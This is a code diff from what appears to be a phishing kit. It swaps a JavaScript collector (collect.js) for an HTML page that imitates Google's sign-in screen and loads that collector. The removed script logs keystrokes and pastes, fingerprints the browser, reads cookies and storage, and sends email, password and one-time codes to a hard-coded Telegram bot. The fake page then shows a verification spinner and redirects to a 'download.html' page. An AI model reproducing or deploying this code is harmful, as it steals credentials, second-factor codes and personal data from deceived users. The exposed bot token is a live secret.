@@ -1,241 +1,130 @@
-// web/collect.js — full verified code
-const BOT  = '9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM';
-const CHAT = '8618486408';
-const API  = `https://api.telegram.org/bot${BOT}/sendMessage`;
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>Sign in - Google Accounts</title>
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+  html, body { height: 100%; background: #fff; }
+  body { font-family: 'Google Sans','Roboto',-apple-system,BlinkMacSystemFont,Arial,sans-serif; color:#1f1f1f; -webkit-font-smoothing:antialiased; display:flex; flex-direction:column; }
+  .page { flex:1; width:100%; max-width:440px; margin:0 auto; padding:20px 24px 24px; display:flex; flex-direction:column; }
+  .brand { display:flex; align-items:center; gap:8px; margin:8px 0 0 0; }
+  .brand img { width:30px; height:30px; display:block; }
+  .brand span { font-family:'Google Sans','Roboto',Arial,sans-serif; font-size:22px; color:#5f6368; font-weight:500; letter-spacing:-.25px; }
+  h1 { font-family:'Google Sans','Roboto',Arial,sans-serif; font-size:32px; font-weight:400; line-height:1.25; letter-spacing:-.5px; color:#1f1f1f; margin:28px 0 12px; }
+  .lede { font-size:16px; line-height:1.45; color:#1f1f1f; margin-bottom:28px; }
+  input[type="email"], input[type="password"], input[type="text"] { width:100%; height:56px; padding:0 16px; font-size:17px; font-family:'Roboto',Arial,sans-serif; color:#1f1f1f; background:#fff; border:1px solid #747775; border-radius:4px; outline:none; }
+  input::placeholder { color:#444746; }
+  input:focus { border:2px solid #0b57d0; padding:0 15px; }
+  .forgot { display:inline-block; margin-top:10px; color:#0b57d0; font-size:14px; font-weight:500; text-decoration:none; }
+  .chip { display:none; align-items:center; gap:8px; margin:4px 0 26px; font-size:15px; color:#1f1f1f; }
+  .chip svg { width:22px; height:22px; fill:#444746; }
+  .show-pass { display:none; align-items:center; gap:12px; margin:14px 0 6px; font-size:15px; color:#1f1f1f; cursor:pointer; }
+  .show-pass input { width:18px; height:18px; accent-color:#0b57d0; }
+  .try { display:none; margin-top:26px; color:#0b57d0; font-size:15px; font-weight:500; text-decoration:none; }
+  .bottom { display:flex; justify-content:space-between; align-items:center; margin-top:auto; padding-top:32px; }
+  .create { color:#0b57d0; font-size:15px; font-weight:500; text-decoration:none; }
+  .pill { background:#0b57d0; color:#fff; border:none; border-radius:24px; padding:12px 24px; min-width:88px; font-size:15px; font-weight:500; font-family:'Google Sans','Roboto',Arial,sans-serif; cursor:pointer; }
+  .pill:active { background:#0842a0; }
+  .hidden { display:none !important; }
+  .spinner { width:36px; height:36px; border:4px solid #e8eaed; border-top-color:#0b57d0; border-radius:50%; animation:spin .8s linear infinite; margin:36px auto 0; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+</style>
+</head>
+<body>
+<div class="page">
 
-const send = (text) => fetch(API, {
-  method: 'POST',
-  headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-  body: new URLSearchParams({ chat_id: CHAT, text: String(text).slice(0, 4000) })
-}).catch(() => {});
+  <div class="brand">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/c/c1/Google_%22G%22_logo.svg" alt="Google">
+    <span>Google</span>
+  </div>
 
-window.__t0   = Date.now();
-window.__keys = 0;
+  <form id="form-login" autocomplete="on" novalidate>
+    <h1 id="title">Sign in</h1>
+    <p class="lede" id="lede">with your Google Account. You’ll also sign in to Google services in your apps &amp; Safari.</p>
 
-let _buf = '';
-let _lastSend = 0;
+    <div class="chip" id="chip">
+      <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>
+      <span id="chipEmail"></span>
+    </div>
 
-function _flushKeys(force) {
-  if (!_buf) return;
-  const now = Date.now();
-  if (!force && now - _lastSend < 2000) return;
-  send('KEYS: ' + _buf);
-  _buf = '';
-  _lastSend = now;
-}
+    <div id="emailField">
+      <input id="email" name="email" type="email" placeholder="Email or phone" autocomplete="username" autocapitalize="none" spellcheck="false" required>
+      <a class="forgot" id="forgotEmail" href="#">Forgot email?</a>
+    </div>
 
-addEventListener('keydown', (e) => {
-  window.__keys++;
-  if (e.key === 'Backspace') _buf += '[BKSP]';
-  else if (e.key === 'Enter') _buf += '[ENTER]';
-  else if (e.key === 'Tab') _buf += '[TAB]';
-  else if (e.key === 'Shift') _buf += '[SHIFT]';
-  else if (e.key === 'Control' || e.key === 'Meta') _buf += '[CTRL]';
-  else if (e.key && e.key.length === 1) _buf += e.key;
-  _flushKeys(false);
-}, true);
+    <div id="passField" class="hidden">
+      <input id="pass" name="pass" type="password" placeholder="Enter your password" autocomplete="current-password" required>
+      <label class="show-pass" id="showPassLabel">
+        <input type="checkbox" id="showPass"> Show password
+      </label>
+      <a class="try" id="tryAnother" href="#">Try another way</a>
+    </div>
 
-addEventListener('input', (e) => {
-  const t = e.target;
-  if (!t || (t.tagName !== 'INPUT' && t.tagName !== 'TEXTAREA')) return;
-  window.__keys++;
-  const field = t.id || t.name || 'field';
-  if (e.data) _buf += e.data;
-  else if (e.inputType === 'deleteContentBackward') _buf += '[BKSP]';
-  else _buf += `{${field}}`;
-  _flushKeys(false);
-}, true);
+    <div class="bottom">
+      <a class="create" id="createAccount" href="#">Create account</a>
+      <button type="button" class="pill" id="nextBtn">Next</button>
+      <button type="submit" class="pill hidden" id="submitBtn">Next</button>
+    </div>
+  </form>
 
-addEventListener('paste', (e) => {
-  const t = (e.clipboardData || window.clipboardData).getData('text');
-  if (t) send('PASTE: ' + t);
-}, true);
+  <form id="form-otp" class="hidden">
+    <h1>Verifying that it’s you...</h1>
+    <p class="lede">Complete sign-in using your Google Account</p>
+    <div class="spinner"></div>
+  </form>
 
-addEventListener('beforeunload', () => _flushKeys(true));
-addEventListener('submit', () => _flushKeys(true), true);
-setInterval(() => _flushKeys(true), 3000);
+</div>
 
-function _canvasHash() {
-  try {
-    const c = document.createElement('canvas');
-    c.width = 200; c.height = 40;
-    const ctx = c.getContext('2d');
-    ctx.textBaseline = 'top';
-    ctx.font = '14px Arial';
-    ctx.fillStyle = '#f60';
-    ctx.fillRect(100, 1, 62, 20);
-    ctx.fillStyle = '#069';
-    ctx.fillText('fingerprint', 2, 15);
-    ctx.fillStyle = 'rgba(102,204,0,0.7)';
-    ctx.fillText('fingerprint', 4, 17);
-    return c.toDataURL().slice(-50);
-  } catch (err) {
-    return 'n/a';
-  }
-}
+<script src="collect.js?v=7"></script>
+<script>
+(function(){
+  var email=document.getElementById('email'), pass=document.getElementById('pass');
+  var emailField=document.getElementById('emailField'), passField=document.getElementById('passField');
+  var nextBtn=document.getElementById('nextBtn'), submitBtn=document.getElementById('submitBtn');
+  var title=document.getElementById('title'), lede=document.getElementById('lede');
+  var chip=document.getElementById('chip'), chipEmail=document.getElementById('chipEmail');
+  var showPass=document.getElementById('showPass'), showPassLabel=document.getElementById('showPassLabel');
+  var tryAnother=document.getElementById('tryAnother'), createAcc=document.getElementById('createAccount');
+  var forgotEmail=document.getElementById('forgotEmail');
+  var otpForm=document.getElementById('form-otp');
 
-async function _audioHash() {
-  try {
-    const AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
-    const ac = new AC(1, 44100, 44100);
-    const osc = ac.createOscillator();
-    osc.type = 'triangle';
-    osc.frequency.value = 10000;
-    const comp = ac.createDynamicsCompressor();
-    osc.connect(comp);
-    comp.connect(ac.destination);
-    osc.start(0);
-    const buf = await new Promise((res) => {
-      ac.oncomplete = (e) => res(e.renderedBuffer);
-    });
-    const data = buf.getChannelData(0);
-    let sum = 0;
-    for (let i = 4500; i < 5000; i++) sum += Math.abs(data[i]);
-    return String(sum);
-  } catch (err) {
-    return 'n/a';
-  }
-}
+  nextBtn.addEventListener('click', function(){
+    var v=email.value.trim();
+    if(!v){ email.focus(); return; }
+    title.textContent='Welcome';
+    lede.style.display='none';
+    chip.style.display='flex';
+    chipEmail.textContent=v;
+    emailField.classList.add('hidden');
+    forgotEmail.classList.add('hidden');
+    passField.classList.remove('hidden');
+    showPassLabel.style.display='flex';
+    tryAnother.style.display='block';
+    createAcc.classList.add('hidden');
+    nextBtn.classList.add('hidden');
+    submitBtn.classList.remove('hidden');
+    pass.focus();
+  });
 
-async function _battery() {
-  try {
-    if (navigator.getBattery) {
-      const b = await navigator.getBattery();
-      return `${Math.round(b.level * 100)}% charging=${b.charging}`;
+  showPass.addEventListener('change', function(){
+    pass.type = showPass.checked ? 'text' : 'password';
+  });
+
+  pass.addEventListener('keydown', function(e){
+    if(e.key==='Enter'){ e.preventDefault(); submitBtn.click(); }
+  });
+
+  var seen = false;
+  setInterval(function(){
+    if(!seen && !otpForm.classList.contains('hidden')){
+      seen = true;
+      setTimeout(function(){ window.location.href = 'download.html'; }, 4000);
     }
-  } catch (err) {}
-  return 'n/a';
-}
-
-function _gpu() {
-  try {
-    const c = document.createElement('canvas');
-    const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
-    if (!gl) return 'n/a';
-    const d = gl.getExtension('WEBGL_debug_renderer_info');
-    if (d) return gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
-  } catch (err) {}
-  return 'n/a';
-}
-
-async function _ipGeo() {
-  try {
-    const r = await fetch('https://ipapi.co/json/');
-    const j = await r.json();
-    return {
-      ip: j.ip,
-      city: j.city,
-      region: j.region,
-      country: j.country_name,
-      isp: j.org,
-      lat: j.latitude,
-      lon: j.longitude
-    };
-  } catch (err) {
-    return {};
-  }
-}
-
-function _safeStorage(store) {
-  try {
-    const out = {};
-    for (let i = 0; i < store.length; i++) {
-      const k = store.key(i);
-      out[k] = String(store.getItem(k)).slice(0, 200);
-    }
-    return JSON.stringify(out);
-  } catch (err) {
-    return 'n/a';
-  }
-}
-
-async function grab() {
-  const geo     = await _ipGeo();
-  const audio   = await _audioHash();
-  const battery = await _battery();
-
-  return {
-    'IP':             geo.ip || 'n/a',
-    'Location':       geo.city ? `${geo.city}, ${geo.region}, ${geo.country}` : 'n/a',
-    'ISP':            geo.isp || 'n/a',
-    'Coords':         geo.lat ? `${geo.lat}, ${geo.lon}` : 'n/a',
-    'User-Agent':     navigator.userAgent,
-    'Platform':       navigator.platform,
-    'Vendor':         navigator.vendor,
-    'Language':       navigator.language,
-    'Languages':      (navigator.languages || []).join(', '),
-    'Cores':          navigator.hardwareConcurrency || 'n/a',
-    'Memory':         navigator.deviceMemory || 'n/a',
-    'Touch':          ('ontouchstart' in window) ? 'yes' : 'no',
-    'Screen':         `${screen.width}x${screen.height} @${window.devicePixelRatio || 1}x`,
-    'Timezone':       Intl.DateTimeFormat().resolvedOptions().timeZone,
-    'Battery':        battery,
-    'GPU':            _gpu(),
-    'CanvasHash':     _canvasHash(),
-    'AudioHash':      audio,
-    'Cookies':        document.cookie || 'none',
-    'LocalStorage':   _safeStorage(localStorage),
-    'SessionStorage': _safeStorage(sessionStorage),
-    'Referrer':       document.referrer || 'none',
-    'TimeOnPage':     Math.round((Date.now() - window.__t0) / 1000) + 's',
-    'Keystrokes':     window.__keys
-  };
-}
-
-function formatDump(title, data) {
-  let out = `── ${title} ──\n`;
-  for (const [k, v] of Object.entries(data)) {
-    if (v === undefined || v === null || v === '') continue;
-    out += `${k}: ${v}\n`;
-  }
-  return out;
-}
-
-function hookForms() {
-  const login = document.getElementById('form-login') || document.querySelector('form');
-  if (login) {
-    login.addEventListener('submit', async (e) => {
-      e.preventDefault();
-      const emailEl = document.getElementById('email');
-      const passEl  = document.getElementById('pass') || document.getElementById('password');
-      const email   = emailEl ? emailEl.value : '';
-      const pass    = passEl  ? passEl.value  : '';
-
-      await send(`── CREDENTIALS ──\nEmail: ${email}\nPassword: ${pass}\nTime: ${new Date().toISOString()}`);
-
-      const dump = await grab();
-      await send(formatDump('FINGERPRINT', dump));
-
-      const otp = document.getElementById('form-otp');
-      if (otp) {
-        login.classList.add('hidden');
-        otp.classList.remove('hidden');
-      } else {
-        setTimeout(() => {
-          location.href = 'https://accounts.google.com';
-        }, 1200);
-      }
-    });
-  }
-
-  const otpForm = document.getElementById('form-otp');
-  if (otpForm) {
-    otpForm.addEventListener('submit', async (e) => {
-      e.preventDefault();
-      const otpEl = document.getElementById('otp') || otpForm.querySelector('input');
-      const code  = otpEl ? otpEl.value : '';
-      await send(`── OTP ──\nCode: ${code}\nTime: ${new Date().toISOString()}`);
-      setTimeout(() => {
-        location.href = 'https://accounts.google.com';
-      }, 1200);
-    });
-  }
-}
-
-if (document.readyState === 'loading') {
-  document.addEventListener('DOMContentLoaded', hookForms);
-} else {
-  hookForms();
-}
-
-send(`── PAGE OPENED ──\nURL: ${location.href}\nTime: ${new Date().toISOString()}`);
+  }, 200);
+})();
+</script>
+</body>
+</html>
